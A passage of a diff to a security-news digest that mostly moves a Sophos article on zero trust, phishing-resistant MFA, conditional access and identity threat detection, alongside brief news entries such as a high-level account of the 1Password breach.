+Better user experience over time. Risk-based decisions let low-risk, healthy-device sign-ins pass smoothly and reserve friction for unusual activity.
+
+The most secure MFA: phishing-resistant authentication
+
+The strongest MFA available today is phishing-resistant, public-key authentication based on FIDO2/WebAuthn, delivered through hardware security keys or device-bound passkeys. Not all MFA is equal, and the differences matter.
+
+Method
+
+Phishing resistance
+
+Typical weakness
+
+SMS or voice codes
+
+Low
+
+SIM swapping, interception
+
+Email codes
+
+Low
+
+Relies on a possibly compromised mailbox
+
+Authenticator app one-time codes (TOTP)
+
+Low to moderate
+
+Codes can be relayed by a fake login page
+
+Push approval
+
+Moderate
+
+MFA fatigue and prompt-bombing; number matching helps
+
+Smart card or certificate (PIV/CAC)
+
+High
+
+Heavy infrastructure and lifecycle cost
+
+FIDO2 hardware security key
+
+Highest
+
+Loss and replacement logistics
+
+Passkey bound to a managed device
+
+High
+
+Depends on device security and sync policy
+
+Why FIDO2 is stronger. During sign-in, the key signs a challenge that is cryptographically tied to the real website's domain. A look-alike phishing site cannot obtain a valid response, and no shared secret or one-time code exists to steal or replay. Adversary-in-the-middle phishing kits, which defeat codes and many push prompts, fail against it.
+
+Practical guidance.
+
+Require hardware security keys, or device-bound passkeys on managed devices, for administrators and other high-risk roles first.
+
+Register at least two authenticators per person so that a lost key does not lock someone out.
+
+Disable weaker fallback methods once rollout is complete; an attacker will target the weakest method that still works.
+
+Pair authentication with device trust, since a strong login on a compromised device still carries risk.
+
+Strong authentication proves who is signing in, but it does not say whether a given sign-in should be allowed. That decision is made by conditional access.
+
+Conditional access policies
+
+Conditional access is the policy engine that makes zero trust operational: it evaluates signals about each sign-in and decides whether to allow, challenge or block it.
+
+A policy follows an if-then pattern. If a user in a given group accesses a given application under certain conditions, then require a specific control.
+
+Signal (the if)
+
+Examples
+
+User and role
+
+Administrator, finance staff, contractor, guest
+
+Device state
+
+Managed, compliant, encrypted, patched, jailbroken
+
+Location and network
+
+Trusted country, anonymizing proxy, impossible travel
+
+Application sensitivity
+
+Payroll system versus a company wiki
+
+Real-time risk
+
+Leaked credentials, unusual sign-in behavior, malware activity
+
+Decision (the then)
+
+Examples
+
+Allow
+
+Low-risk sign-in from a compliant device
+
+Require stronger authentication
+
+Phishing-resistant MFA for admins or risky sessions
+
+Limit the session
+
+Read-only access, no downloads, shorter session lifetime
+
+Require a compliant device or password reset
+
+Remediate before access continues
+
+Block
+
+Legacy protocols, high-risk sign-ins, disallowed regions
+
+Typical baseline policies. Require phishing-resistant MFA for all administrators; block legacy authentication; require compliant devices for sensitive applications; step up authentication when sign-in risk is elevated; and limit or block access from unmanaged devices.
+
+Why it matters. Static rules treat every login alike. Conditional access scales the strength of the challenge to the level of risk, which strengthens security where it counts and avoids needless friction where it does not.
+
+Prevention controls such as MFA and conditional access will still miss some attacks, and their policies can drift or contain gaps. Identity threat detection and response covers that remaining risk.
+
+Identity threat detection and response (ITDR)
+
+ITDR adds the detection layer that prevention controls lack: it watches identity systems for attacks and weaknesses, and responds when something slips through. Zero trust, MFA and conditional access decide who gets in; ITDR checks whether those decisions are being abused or undermined.
+
+Typical ITDR capabilities include continuous assessment of identity posture and misconfigurations, monitoring for compromised credentials, detection of suspicious identity behavior such as unusual privilege changes or token abuse, and automated response such as disabling an account or revoking sessions. For example, Sophos ITDR is offered for Sophos XDR and Sophos MDR customers, and combines identity-risk monitoring with dark web credential scanning.
+
+How the four layers work together
+
+No single control stops every identity attack. Each layer covers a gap in the others, so an attacker must defeat all of them in sequence rather than just one.
+
+Attack stage
+
+Common technique
+
+Layer that stops or limits it
+
+Obtain credentials
+
+Phishing, password spraying, credential stuffing, leaked passwords
+
+Phishing-resistant MFA makes stolen passwords and relayed codes useless; ITDR flags exposed credentials so they can be reset early
+
+Bypass MFA
+
+Adversary-in-the-middle phishing, MFA fatigue, SIM swapping, help-desk social engineering
+
+FIDO2 keys and passkeys resist relay; removing weak fallbacks and hardening recovery closes the side doors
+
+Use a stolen session or token
+
+Session hijacking, token theft from a compromised device
+
+Conditional access requires a compliant device, short session lifetimes and re-evaluation on risk; ITDR detects anomalous token use
+
+Escalate privileges
+
+Over-privileged accounts, misconfigured groups, new admin roles
+
+Zero trust least privilege and just-in-time access limit what exists to abuse; ITDR alerts on risky permission changes and misconfigurations
+
+Move laterally
+
+Reusing credentials across systems
+
+Micro-segmentation and per-request verification confine the attacker; ITDR spots unusual access patterns
+
+Persist or exfiltrate
+
+New credentials, hidden mailbox rules, bulk downloads
+
+Conditional access session limits; ITDR automated response disables the account and revokes sessions
+
+Three feedback loops make the combination stronger than the sum of its parts:
+
+Detection tightens prevention. When ITDR spots a risky user or leaked credential, that risk signal can drive conditional access to demand stronger authentication, restrict the session or block access.
+
+Prevention reduces noise. Phishing-resistant MFA and least privilege remove entire classes of attack, so ITDR alerts that remain are fewer and more meaningful.
+
+Posture assessment shrinks the attack surface. ITDR finds stale accounts, excessive privileges and weak configurations that zero trust policy then corrects, including the gaps in conditional access coverage itself.
+
+The result is defense in depth for identity. Phishing-resistant MFA makes credential attacks much harder, conditional access limits what a stolen session can do, zero trust confines any intruder to a small slice of the environment, and ITDR shortens the time between compromise and containment.
+
+Benefits of using the four layers together
+
+Used together, the layers deliver benefits that none of them provide alone. No combination eliminates risk, but the overall likelihood and impact of a successful identity attack fall substantially.
+
+Fewer successful attacks. Phishing-resistant MFA removes the most common routes in, such as phishing, password reuse and code relay, so far fewer attempts reach the later stages.
+
+No single point of failure. If one control is bypassed, misconfigured or unavailable, another still stands in the attacker’s path. An attacker must defeat authentication, policy, segmentation and monitoring in sequence.
+
+Smaller damage when something does fail. Least privilege, segmentation and short, risk-evaluated sessions limit what a compromised account can reach, so incidents stay contained.
+
+Faster detection and response. ITDR and automated actions such as disabling an account or revoking sessions shorten the time an attacker stays undetected, which is often what determines the cost of a breach.
+
+Adaptive security with less friction. Because risk signals drive conditional access, low-risk users pass smoothly while risky sessions face stronger challenges or are blocked.
+
+Continuous improvement. Detection findings, such as stale accounts, excessive privileges and policy gaps, feed back into zero trust policy, so the environment becomes harder to attack over time.
+
+Better evidence for audits and investigations. Every access decision and identity event is recorded and can be traced, which supports compliance and incident response.
+
+Metrics that support the layered approach
+
+Published studies and industry reports back each layer with measurable results, though none test all four layers together. The figures below come from different studies, so treat them as supporting evidence rather than one combined forecast.
+
+Layer
+
+Metric
+
+Source
+
+Identity as the target
+
+Stolen credentials were the initial access vector in 22% of breaches in the 2025 Verizon report, and 54% of ransomware victims had credentials in infostealer logs
+
+Verizon, SpyCloud
+
+MFA
+
+MFA cut the risk of account compromise by 99.22% overall and 98.56% when credentials had leaked
+
+Microsoft Research
+
+MFA
+
+More than 99.9% of compromised Microsoft accounts did not use MFA
+
+Microsoft
+
+Phishing-resistant MFA
+
+Google reported no confirmed account takeovers among 85,000+ employees after requiring physical security keys; a two-year study found one-time codes failed about 3% of the time versus 0% for keys
+
+Krebs on Security, TechTarget
+
+Conditional access
+
+Challenging suspicious sign-ins cut Microsoft account hacking by more than 80%
+
+Microsoft
+
+Conditional access and identity protection
+
+A commissioned Forrester study found a 30% reduction in identity-related risk exposure for a composite organization
+
+Microsoft and Forrester
+
+Zero trust, MFA and conditional access
+
+A commissioned Forrester study reported a 25% to 35% improvement in mean time to respond
+
+Forrester
+
+Detection and response
+
+Breaches that took longer than 200 days to contain cost $1.14 million more on average; the average lifecycle was 241 days
+
+IBM report coverage
+
+Detection and response
+
+Organizations that detected a breach internally saved $900,000 compared with those told by the attacker
+
+Help Net Security
+
+Detection and response
+
+Extensive use of AI and automation in security saved $1.9 million per breach and shortened the lifecycle by 80 days
+
+IBM
+
+How to read these figures. Several come from vendor-commissioned or single-company data, such as Microsoft’s own tenants, Google’s workforce and Forrester composite models, so results will vary. The IBM figures cover automation and detection in general, not ITDR specifically. Credential abuse is also shifting: Infosecurity Magazine reports that the 2026 Verizon report found vulnerability exploitation overtaking it as the top initial access vector, with credential abuse at 13%, partly because pretexting was counted separately. Credentials remain a major route, so identity controls matter, but they should sit alongside patching and other defenses.
+
+Taken together, the data points the same way for each layer. MFA, and phishing-resistant MFA in particular, removes most credential attacks. Risk-based conditional access further reduces successful compromises. Faster detection and containment lowers the cost of those that remain.
+
+Deploying all four layers is demanding, however. The next section describes the obstacles organizations meet and how to overcome them.
+
+Obstacles to deployment
+
+The main obstacles are rarely the technology itself; they are legacy systems, incomplete asset and identity inventories, user resistance, cost, and organizational habits.
+
+1. Legacy systems and protocols. Older applications, on-premises servers and operational technology often cannot use modern authentication. They may rely on basic authentication, NTLM or shared service accounts, which conditional access cannot evaluate well. Mitigations include placing legacy apps behind an identity-aware proxy, wrapping them with a modern gateway, replacing them on a funded schedule, and isolating what cannot be changed.
+
+2. Poor visibility into assets and identities. You cannot write least-privilege policy for resources you have not inventoried. Many organizations have stale accounts, orphaned service accounts, shadow IT and unmanaged devices. A realistic first phase is discovery: users, devices, applications, data flows and who needs access to what.
+
+3. Identity-system sprawl. Multiple directories, inconsistent group structures and unclear ownership make consistent policy hard. Consolidating on a single authoritative identity provider, with clean role definitions, is usually a prerequisite.
+
+4. User resistance and friction. People dislike extra prompts, and enrolling hardware keys is a change in habit. Poorly tuned policies cause lockouts and help-desk surges, which erode executive support. Clear communication, staged rollout, pilot groups and good self-service enrollment reduce the pain.
+
+5. Account recovery as the weak link. If a lost key can be bypassed by a phone call to the help desk or an SMS reset, attackers will use that route. Recovery needs strong identity proofing, such as verified in-person or video checks, manager approval for high-risk roles, and spare authenticators issued in advance.
+
+6. Device diversity and unmanaged devices. Device-compliance checks require device management. Bring-your-own-device programs, contractors and shared kiosks complicate this. Options include app-level protection, browser-isolated sessions and limited access for unmanaged devices.
+
+7. Cost and resourcing. Hardware keys, device-management and identity licenses, integration work and training all cost money, and zero trust competes with other priorities. Costs are easier to justify when tied to reduced breach and fraud risk, and when the rollout starts with the highest-risk users and systems.
+
+8. Policy complexity and risk of lockout. Overlapping or conflicting conditional access rules can accidentally block everyone, including administrators. Use report-only or audit modes first, maintain tested emergency (break-glass) accounts excluded from policies and protected by strong controls, and review policies under change control.
+
+9. Skills and organizational culture. Zero trust crosses identity, network, endpoint, application and data teams that often work separately. Without an executive sponsor, shared ownership and clear metrics, it stalls as a collection of disconnected projects.
+
+10. Third-party and partner access. External users and vendors may not support your authentication standards. Federation, guest identities with scoped access, and contractual security requirements help.
+
+11. Alert fatigue and unclear response ownership. ITDR is only useful if someone acts on its findings. Without tuned detections and agreed playbooks, teams drown in alerts or hesitate to disable accounts. Define who responds, which actions can be automated safely, and consider a managed detection service if in-house coverage is thin.
+
+A practical rollout and conclusion
+
+A phased rollout that starts with the highest-risk identities and builds outward is the most reliable path, and it can show security gains within months rather than years.
+
+Discover and baseline. Inventory identities, devices, applications and data; consolidate on one identity provider; turn on logging.
+
+Protect privileged access first. Enforce phishing-resistant MFA for administrators and executives, and set up tested break-glass accounts.
+
+Block the obvious. Disable legacy authentication and apply baseline conditional access policies in report-only mode, then enforce them.
+
+Add device trust. Enroll devices in management and require compliance for sensitive applications.
+
+Expand to all users. Roll out passkeys or security keys in waves, harden account recovery, and retire weaker authentication methods.
+
+Segment and monitor. Apply least-privilege and micro-segmentation to critical systems, deploy ITDR to monitor identity systems and automate response, and tune conditional access policies using sign-in and risk data.
+
+Measure and iterate. Track phishing-resistant MFA coverage, blocked legacy sign-ins, mean time to detect and help-desk lockout rates.
+
+Zero trust is a journey, not a product. Phishing-resistant MFA closes the most common door attackers use, conditional access ensures every request is judged on current risk rather than past trust, zero trust architecture limits the reach of any intruder, and ITDR catches and contains what the other layers miss. The obstacles are real, but each can be managed with inventory, staged enforcement, strong recovery processes, tuned monitoring and executive backing. Organizations that start with their most privileged accounts see risk fall quickly and build momentum for the broader program.
+
 ### [pymilvus 3.0.6: How a Hijacked sre-ci-robot Account Shipped a Credential Stealer Through Trusted Publishing](https://snyk.io/blog/pymilvus-pypi-compromise-credential-stealer/)
 2026-12-22 · Snyk Blog · Snyk
 Evidence: first-party · single source · full text
@@ -13034,364 +13890,6 @@ This campaign set up repositories, inflated its rankings and changed its files w
 The check that matters most runs on the machine where the agent is about to execute the skill, against the exact files it's about to run. That's the same lesson from our ToxicSkills research earlier this year, which found 76 confirmed malicious payloads among 3,984 skills from ClawHub and skills.sh.
 
 If you have questions about your exposure, contact your Snyk account team or Snyk Support.
-
-### [How Zero Trust, MFA, Conditional Access and ITDR Stop Identity Attacks](https://www.sophos.com/en-us/blog/how-zero-trust-mfa-conditional-access-and-itdr-stop-identity-attacks)
-2026-12-22 · Sophos Blogs · Sophos
-Evidence: first-party · single source · full text
-
-> Identity threat detection and response (ITDR) ITDR adds the detection layer that prevention controls lack: it watches identity systems for attacks and weaknesses, and responds...
-
-This article is part of an ongoing series from Sophos frontline security operations specialists, sharing the expertise they use to strengthen our industry-leading Managed Detection and Response (MDR) service and defend customers against evolving AI-era threats.
-
-Why the perimeter failed
-
-Traditional security assumed that anything inside the corporate network could be trusted. That assumption broke down as work moved to cloud services, personal devices, remote locations and third-party partners. Once an attacker steals a single credential, a perimeter model lets them move freely. Zero trust, as described in NIST SP 800-207, starts from the opposite premise: no user, device or network location is trusted by default. Every access request is authenticated, authorized and evaluated against current context before it is granted, and access is limited to the specific resource needed. Three principles anchor the model: verify explicitly, grant least privilege, and assume breach. The sections that follow cover the three controls that make those principles enforceable in daily operations: strong MFA, conditional access and ITDR. Identity is the focus because attackers now log in far more often than they break in.
-
-Advantages of a zero-trust model
-
-Zero trust reduces the damage a single compromised account or device can cause, while giving security teams better visibility and giving users more flexible access.
-
-Smaller blast radius. Least-privilege access and micro-segmentation stop an intruder who lands on one system from reaching the rest. Lateral movement, the step that turns a minor incident into a breach, becomes much harder.
-
-Protection for a distributed workforce. Access decisions depend on identity, device health and context rather than network location, so the same policy covers the office, home, and cloud-hosted applications.
-
-Stronger defense against credential theft. Stolen passwords are not enough on their own, because the device, risk level and location are also checked at each request.
-
-Better visibility and detection. Because every request is evaluated and logged, teams get a continuous record of who accessed what, from where, and under which conditions. That data speeds up investigation and anomaly detection.
-
-Easier compliance. Granular access controls and audit trails map well to frameworks such as NIST, ISO 27001, HIPAA and PCI DSS.
-
-Safer cloud and partner access. Contractors, vendors and SaaS applications can be given narrow, time-limited access without extending network trust.
-
-Better user experience over time. Risk-based decisions let low-risk, healthy-device sign-ins pass smoothly and reserve friction for unusual activity.
-
-The most secure MFA: phishing-resistant authentication
-
-The strongest MFA available today is phishing-resistant, public-key authentication based on FIDO2/WebAuthn, delivered through hardware security keys or device-bound passkeys. Not all MFA is equal, and the differences matter.
-
-Method
-
-Phishing resistance
-
-Typical weakness
-
-SMS or voice codes
-
-Low
-
-SIM swapping, interception
-
-Email codes
-
-Low
-
-Relies on a possibly compromised mailbox
-
-Authenticator app one-time codes (TOTP)
-
-Low to moderate
-
-Codes can be relayed by a fake login page
-
-Push approval
-
-Moderate
-
-MFA fatigue and prompt-bombing; number matching helps
-
-Smart card or certificate (PIV/CAC)
-
-High
-
-Heavy infrastructure and lifecycle cost
-
-FIDO2 hardware security key
-
-Highest
-
-Loss and replacement logistics
-
-Passkey bound to a managed device
-
-High
-
-Depends on device security and sync policy
-
-Why FIDO2 is stronger. During sign-in, the key signs a challenge that is cryptographically tied to the real website's domain. A look-alike phishing site cannot obtain a valid response, and no shared secret or one-time code exists to steal or replay. Adversary-in-the-middle phishing kits, which defeat codes and many push prompts, fail against it.
-
-Practical guidance.
-
-Require hardware security keys, or device-bound passkeys on managed devices, for administrators and other high-risk roles first.
-
-Register at least two authenticators per person so that a lost key does not lock someone out.
-
-Disable weaker fallback methods once rollout is complete; an attacker will target the weakest method that still works.
-
-Pair authentication with device trust, since a strong login on a compromised device still carries risk.
-
-Strong authentication proves who is signing in, but it does not say whether a given sign-in should be allowed. That decision is made by conditional access.
-
-Conditional access policies
-
-Conditional access is the policy engine that makes zero trust operational: it evaluates signals about each sign-in and decides whether to allow, challenge or block it.
-
-A policy follows an if-then pattern. If a user in a given group accesses a given application under certain conditions, then require a specific control.
-
-Signal (the if)
-
-Examples
-
-User and role
-
-Administrator, finance staff, contractor, guest
-
-Device state
-
-Managed, compliant, encrypted, patched, jailbroken
-
-Location and network
-
-Trusted country, anonymizing proxy, impossible travel
-
-Application sensitivity
-
-Payroll system versus a company wiki
-
-Real-time risk
-
-Leaked credentials, unusual sign-in behavior, malware activity
-
-Decision (the then)
-
-Examples
-
-Allow
-
-Low-risk sign-in from a compliant device
-
-Require stronger authentication
-
-Phishing-resistant MFA for admins or risky sessions
-
-Limit the session
-
-Read-only access, no downloads, shorter session lifetime
-
-Require a compliant device or password reset
-
-Remediate before access continues
-
-Block
-
-Legacy protocols, high-risk sign-ins, disallowed regions
-
-Typical baseline policies. Require phishing-resistant MFA for all administrators; block legacy authentication; require compliant devices for sensitive applications; step up authentication when sign-in risk is elevated; and limit or block access from unmanaged devices.
-
-Why it matters. Static rules treat every login alike. Conditional access scales the strength of the challenge to the level of risk, which strengthens security where it counts and avoids needless friction where it does not.
-
-Prevention controls such as MFA and conditional access will still miss some attacks, and their policies can drift or contain gaps. Identity threat detection and response covers that remaining risk.
-
-Identity threat detection and response (ITDR)
-
-ITDR adds the detection layer that prevention controls lack: it watches identity systems for attacks and weaknesses, and responds when something slips through. Zero trust, MFA and conditional access decide who gets in; ITDR checks whether those decisions are being abused or undermined.
-
-Typical ITDR capabilities include continuous assessment of identity posture and misconfigurations, monitoring for compromised credentials, detection of suspicious identity behavior such as unusual privilege changes or token abuse, and automated response such as disabling an account or revoking sessions. For example, Sophos ITDR is offered for Sophos XDR and Sophos MDR customers, and combines identity-risk monitoring with dark web credential scanning.
-
-How the four layers work together
-
-No single control stops every identity attack. Each layer covers a gap in the others, so an attacker must defeat all of them in sequence rather than just one.
-
-Attack stage
-
-Common technique
-
-Layer that stops or limits it
-
-Obtain credentials
-
-Phishing, password spraying, credential stuffing, leaked passwords
-
-Phishing-resistant MFA makes stolen passwords and relayed codes useless; ITDR flags exposed credentials so they can be reset early
-
-Bypass MFA
-
-Adversary-in-the-middle phishing, MFA fatigue, SIM swapping, help-desk social engineering
-
-FIDO2 keys and passkeys resist relay; removing weak fallbacks and hardening recovery closes the side doors
-
-Use a stolen session or token
-
-Session hijacking, token theft from a compromised device
-
-Conditional access requires a compliant device, short session lifetimes and re-evaluation on risk; ITDR detects anomalous token use
-
-Escalate privileges
-
-Over-privileged accounts, misconfigured groups, new admin roles
-
-Zero trust least privilege and just-in-time access limit what exists to abuse; ITDR alerts on risky permission changes and misconfigurations
-
-Move laterally
-
-Reusing credentials across systems
-
-Micro-segmentation and per-request verification confine the attacker; ITDR spots unusual access patterns
-
-Persist or exfiltrate
-
-New credentials, hidden mailbox rules, bulk downloads
-
-Conditional access session limits; ITDR automated response disables the account and revokes sessions
-
-Three feedback loops make the combination stronger than the sum of its parts:
-
-Detection tightens prevention. When ITDR spots a risky user or leaked credential, that risk signal can drive conditional access to demand stronger authentication, restrict the session or block access.
-
-Prevention reduces noise. Phishing-resistant MFA and least privilege remove entire classes of attack, so ITDR alerts that remain are fewer and more meaningful.
-
-Posture assessment shrinks the attack surface. ITDR finds stale accounts, excessive privileges and weak configurations that zero trust policy then corrects, including the gaps in conditional access coverage itself.
-
-The result is defense in depth for identity. Phishing-resistant MFA makes credential attacks much harder, conditional access limits what a stolen session can do, zero trust confines any intruder to a small slice of the environment, and ITDR shortens the time between compromise and containment.
-
-Benefits of using the four layers together
-
-Used together, the layers deliver benefits that none of them provide alone. No combination eliminates risk, but the overall likelihood and impact of a successful identity attack fall substantially.
-
-Fewer successful attacks. Phishing-resistant MFA removes the most common routes in, such as phishing, password reuse and code relay, so far fewer attempts reach the later stages.
-
-No single point of failure. If one control is bypassed, misconfigured or unavailable, another still stands in the attacker’s path. An attacker must defeat authentication, policy, segmentation and monitoring in sequence.
-
-Smaller damage when something does fail. Least privilege, segmentation and short, risk-evaluated sessions limit what a compromised account can reach, so incidents stay contained.
-
-Faster detection and response. ITDR and automated actions such as disabling an account or revoking sessions shorten the time an attacker stays undetected, which is often what determines the cost of a breach.
-
-Adaptive security with less friction. Because risk signals drive conditional access, low-risk users pass smoothly while risky sessions face stronger challenges or are blocked.
-
-Continuous improvement. Detection findings, such as stale accounts, excessive privileges and policy gaps, feed back into zero trust policy, so the environment becomes harder to attack over time.
-
-Better evidence for audits and investigations. Every access decision and identity event is recorded and can be traced, which supports compliance and incident response.
-
-Metrics that support the layered approach
-
-Published studies and industry reports back each layer with measurable results, though none test all four layers together. The figures below come from different studies, so treat them as supporting evidence rather than one combined forecast.
-
-Layer
-
-Metric
-
-Source
-
-Identity as the target
-
-Stolen credentials were the initial access vector in 22% of breaches in the 2025 Verizon report, and 54% of ransomware victims had credentials in infostealer logs
-
-Verizon, SpyCloud
-
-MFA
-
-MFA cut the risk of account compromise by 99.22% overall and 98.56% when credentials had leaked
-
-Microsoft Research
-
-MFA
-
-More than 99.9% of compromised Microsoft accounts did not use MFA
-
-Microsoft
-
-Phishing-resistant MFA
-
-Google reported no confirmed account takeovers among 85,000+ employees after requiring physical security keys; a two-year study found one-time codes failed about 3% of the time versus 0% for keys
-
-Krebs on Security, TechTarget
-
-Conditional access
-
-Challenging suspicious sign-ins cut Microsoft account hacking by more than 80%
-
-Microsoft
-
-Conditional access and identity protection
-
-A commissioned Forrester study found a 30% reduction in identity-related risk exposure for a composite organization
-
-Microsoft and Forrester
-
-Zero trust, MFA and conditional access
-
-A commissioned Forrester study reported a 25% to 35% improvement in mean time to respond
-
-Forrester
-
-Detection and response
-
-Breaches that took longer than 200 days to contain cost $1.14 million more on average; the average lifecycle was 241 days
-
-IBM report coverage
-
-Detection and response
-
-Organizations that detected a breach internally saved $900,000 compared with those told by the attacker
-
-Help Net Security
-
-Detection and response
-
-Extensive use of AI and automation in security saved $1.9 million per breach and shortened the lifecycle by 80 days
-
-IBM
-
-How to read these figures. Several come from vendor-commissioned or single-company data, such as Microsoft’s own tenants, Google’s workforce and Forrester composite models, so results will vary. The IBM figures cover automation and detection in general, not ITDR specifically. Credential abuse is also shifting: Infosecurity Magazine reports that the 2026 Verizon report found vulnerability exploitation overtaking it as the top initial access vector, with credential abuse at 13%, partly because pretexting was counted separately. Credentials remain a major route, so identity controls matter, but they should sit alongside patching and other defenses.
-
-Taken together, the data points the same way for each layer. MFA, and phishing-resistant MFA in particular, removes most credential attacks. Risk-based conditional access further reduces successful compromises. Faster detection and containment lowers the cost of those that remain.
-
-Deploying all four layers is demanding, however. The next section describes the obstacles organizations meet and how to overcome them.
-
-Obstacles to deployment
-
-The main obstacles are rarely the technology itself; they are legacy systems, incomplete asset and identity inventories, user resistance, cost, and organizational habits.
-
-1. Legacy systems and protocols. Older applications, on-premises servers and operational technology often cannot use modern authentication. They may rely on basic authentication, NTLM or shared service accounts, which conditional access cannot evaluate well. Mitigations include placing legacy apps behind an identity-aware proxy, wrapping them with a modern gateway, replacing them on a funded schedule, and isolating what cannot be changed.
-
-2. Poor visibility into assets and identities. You cannot write least-privilege policy for resources you have not inventoried. Many organizations have stale accounts, orphaned service accounts, shadow IT and unmanaged devices. A realistic first phase is discovery: users, devices, applications, data flows and who needs access to what.
-
-3. Identity-system sprawl. Multiple directories, inconsistent group structures and unclear ownership make consistent policy hard. Consolidating on a single authoritative identity provider, with clean role definitions, is usually a prerequisite.
-
-4. User resistance and friction. People dislike extra prompts, and enrolling hardware keys is a change in habit. Poorly tuned policies cause lockouts and help-desk surges, which erode executive support. Clear communication, staged rollout, pilot groups and good self-service enrollment reduce the pain.
-
-5. Account recovery as the weak link. If a lost key can be bypassed by a phone call to the help desk or an SMS reset, attackers will use that route. Recovery needs strong identity proofing, such as verified in-person or video checks, manager approval for high-risk roles, and spare authenticators issued in advance.
-
-6. Device diversity and unmanaged devices. Device-compliance checks require device management. Bring-your-own-device programs, contractors and shared kiosks complicate this. Options include app-level protection, browser-isolated sessions and limited access for unmanaged devices.
-
-7. Cost and resourcing. Hardware keys, device-management and identity licenses, integration work and training all cost money, and zero trust competes with other priorities. Costs are easier to justify when tied to reduced breach and fraud risk, and when the rollout starts with the highest-risk users and systems.
-
-8. Policy complexity and risk of lockout. Overlapping or conflicting conditional access rules can accidentally block everyone, including administrators. Use report-only or audit modes first, maintain tested emergency (break-glass) accounts excluded from policies and protected by strong controls, and review policies under change control.
-
-9. Skills and organizational culture. Zero trust crosses identity, network, endpoint, application and data teams that often work separately. Without an executive sponsor, shared ownership and clear metrics, it stalls as a collection of disconnected projects.
-
-10. Third-party and partner access. External users and vendors may not support your authentication standards. Federation, guest identities with scoped access, and contractual security requirements help.
-
-11. Alert fatigue and unclear response ownership. ITDR is only useful if someone acts on its findings. Without tuned detections and agreed playbooks, teams drown in alerts or hesitate to disable accounts. Define who responds, which actions can be automated safely, and consider a managed detection service if in-house coverage is thin.
-
-A practical rollout and conclusion
-
-A phased rollout that starts with the highest-risk identities and builds outward is the most reliable path, and it can show security gains within months rather than years.
-
-Discover and baseline. Inventory identities, devices, applications and data; consolidate on one identity provider; turn on logging.
-
-Protect privileged access first. Enforce phishing-resistant MFA for administrators and executives, and set up tested break-glass accounts.
-
-Block the obvious. Disable legacy authentication and apply baseline conditional access policies in report-only mode, then enforce them.
-
-Add device trust. Enroll devices in management and require compliance for sensitive applications.
-
-Expand to all users. Roll out passkeys or security keys in waves, harden account recovery, and retire weaker authentication methods.
-
-Segment and monitor. Apply least-privilege and micro-segmentation to critical systems, deploy ITDR to monitor identity systems and automate response, and tune conditional access policies using sign-in and risk data.
-
-Measure and iterate. Track phishing-resistant MFA coverage, blocked legacy sign-ins, mean time to detect and help-desk lockout rates.
-
-Zero trust is a journey, not a product. Phishing-resistant MFA closes the most common door attackers use, conditional access ensures every request is judged on current risk rather than past trust, zero trust architecture limits the reach of any intruder, and ITDR catches and contains what the other layers miss. The obstacles are real, but each can be managed with inventory, staged enforcement, strong recovery processes, tuned monitoring and executive backing. Organizations that start with their most privileged accounts see risk fall quickly and build momentum for the broader program.
 
 ### [Breaking the Agentic Attack Lifecycle: Tactical Defense Against Agentic Offensive Frameworks](https://unit42.paloaltonetworks.com/defense-against-agentic-offensive-frameworks/)
 2026-12-21 · Palo Alto Unit 42 · Palo Alto Networks
@@ -17237,10 +17735,6 @@ Evidence: press · single source · full text
 
 1Password is retiring Linux computers from its internal device fleet after a developer's encounter with a bogus recruiter led to the theft of customer data and the password manager's private source code. The Canadian security biz, which disclosed the breach last month, published its root cause analysis and a technical breakdown of the intrusion on Thursday, revealing a series of security shortcomings that allowed the intruder to get as far as its production environment. The trouble began when a 1Password developer was approached on LinkedIn by a bogus recruiter purporting to be hiring for a backend engineering role at a major European fintech firm. On November 14, the developer ran a malicious coding exercise supplied by the recruiter on their personal computer. The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux machine, which lacked the full suite of mandatory security tools. Having pinched the developer's GitHub authentication token, the intruder began downloading private source code repositories on November 17. Two days later, they got their own code running in production. While 1Password required code changes to be reviewed before they could be merged, its release process allowed code to be tagged for deployment without going through those same checks. The attacker was also able to get their hands on repository-level secrets through workflows running on unreviewed branches. The malicious code was live for 24 minutes before 1Password rolled back the affected backend service. That was enough time for the intruder to make off with customer names, email addresses, account metadata, and tokens used in some account recovery and invitation emails. 1Password still hasn't put a figure on the number of customers affected, although it confirmed the stolen records came exclusively from its US environment. Its European and Canadian environments run on separate infrastructure. The company says its investigation found no evidence that encrypted password vaults were accessed or downloaded and that none of the stolen data, including the recovery tokens, is sufficient on its own to access customer accounts. Recovery and provisioning also require a separate confirmation code sent by email, 1Password says. It has increased those codes from six numeric digits to ten alphanumeric characters. Until its corporate Linux machines are retired, 1Password says they must run the full mandatory security tooling stack to access sensitive company resources. Inbound remote connections to corporate devices, previously prohibited by company policy, are now technically blocked. 1Password has also tightened its release controls and restricted access to publishing credentials. The use of bogus job interviews to compromise developers' machines is a well-worn tactic among North Korean hackers, notably those behind the Contagious Interview campaign, although 1Password has not publicly attributed the intrusion. The password manager says its own investigation is complete, but has enlisted CrowdStrike to independently verify its findings and the effectiveness of its remediation efforts. That work is ongoing. ®
 
-### [Amid Increasing Attacks, Small Businesses Need More Government Support](https://www.darkreading.com/cybersecurity-operations/increasing-attacks-small-businesses-government-support)
-2026-12-18 · Dark Reading
-Evidence: press · single source · no text
-
 ### [Rapid Response Rewind: 2026 Incident Recap | Huntress](https://www.huntress.com/blog/2026-rapid-response-rewind)
 2026-12-18 · Huntress Blog · Huntress
 Evidence: first-party · single source · full text
@@ -17358,6 +17852,10 @@ Identity attacks will continue to exploit legacy flows and trusted applications.
 Expect continued vulnerability research and both responsible and irresponsible disclosures.
 
 Like what you just read? Join us every month for Tradecraft Tuesday—our live webinar where we expose hacker techniques and talk nerdy with live demos. Snag your spot now!
+
+### [Amid Increasing Attacks, Small Businesses Need More Government Support](https://www.darkreading.com/cybersecurity-operations/increasing-attacks-small-businesses-government-support)
+2026-12-18 · Dark Reading
+Evidence: press · single source · no text
 
 ### [TOAD Attacks: How Callback Phishing Weaponizes The Phone Number](https://blog.knowbe4.com/toad-attacks-callback-phishing-phone-number)
 2026-12-18 · KnowBe4 Blog
@@ -18185,80 +18683,6 @@ Evidence: press · 2 sources · full text
 
